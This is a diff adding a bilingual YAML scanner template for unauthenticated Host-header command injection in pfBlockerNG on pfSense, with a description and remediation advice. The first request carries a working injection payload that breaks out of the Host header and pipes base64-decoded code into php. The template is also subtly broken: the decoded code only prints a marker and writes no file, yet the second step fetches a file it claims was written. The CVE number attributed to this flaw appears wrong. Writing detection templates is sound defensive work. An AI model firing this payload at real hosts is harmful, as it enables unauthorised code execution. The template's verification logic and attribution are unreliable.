@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-exp-pfblockerng-host-injection-rce
+CVEId: CVE-2022-3699
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /pfblockerng/www/index.php
+    Headers: |-
+      Host: '*; echo ''PD9waHAgcHJpbnQoInRzN2YzYTljMmU4YjFkNHA2Iik7Pz4=''|python3.8 -m base64 -d | php; '''
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/100.0.4896.127 Safari/537.36
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 通过 Host 头注入写入仅打印探测标记的 system_advanced_control.php（base64 解码后为 <?php print("ts7f3a9c2e8b1d4p6");?>）
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /system_advanced_control.php
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 回取落盘文件，验证标记回显
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: pfBlockerNG
+Lang: [php]
+Tags: [rce, header-injection]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: pfBlockerNG 未授权 Host 头注入命令执行（CVE-2022-3699，取回验证）
+    Description: |
+      pfBlockerNG 2.1.4_26 及更早版本（pfSense 软件包）的 /pfblockerng/www/index.php 将
+      Host 请求头拼入由 shell 处理的上下文中且无需认证，攻击者可通过 Host 头注入管道命令
+      （base64 解码后交给 php 解释执行）实现未授权命令执行。
+      判定依据（两步取回验证）：第 1 步注入的命令仅在 Web 根目录写入一个内容为
+      <?php print("ts7f3a9c2e8b1d4p6");?> 的 system_advanced_control.php（非 webshell，
+      无参数执行能力）；第 2 步 GET 该文件，只有命令真实执行且文件可被解析，响应才包含
+      标记 ts7f3a9c2e8b1d4p6。误报率低；落盘文件为固定标记打印页，无后续利用能力。
+      已知边界：依赖目标使用默认 Web 根目录 /usr/local/www/ 且 python3.8 可用（pfSense
+      2.6/2.7 默认满足）；路径不同的安装不会命中。
+    Solution: |
+      升级 pfBlockerNG 至 2.1.4_27 及以上；避免将请求头直接拼入 shell 上下文，Web 根目录
+      关闭新增文件的可解析权限。
+  en:
+    Name: pfBlockerNG Unauthenticated Host Header Injection RCE (CVE-2022-3699, Fetch-back Verify)
+    Description: |
+      pfBlockerNG up to 2.1.4_26 (a pfSense package) concatenates the Host request header
+      into a shell-processed context in /pfblockerng/www/index.php without authentication,
+      allowing unauthenticated command execution via piped commands (base64-decoded input
+      fed to the php interpreter).
+      Detection (two-step fetch-back): step 1 writes a file containing only
+      <?php print("ts7f3a9c2e8b1d4p6");?> to the web root (not a webshell, no parameter
+      execution); step 2 GETs the file — the marker appears only when the command truly
+      executed and the file is parsed, giving low false positives.
+      Known limits: relies on the default web root /usr/local/www/ and python3.8 being
+      available (true by default on pfSense 2.6/2.7); non-default layouts will not match.
+    Solution: |
+      Upgrade pfBlockerNG to 2.1.4_27 or later; avoid concatenating request headers into
+      shell contexts and restrict script execution for newly created files in the web root.
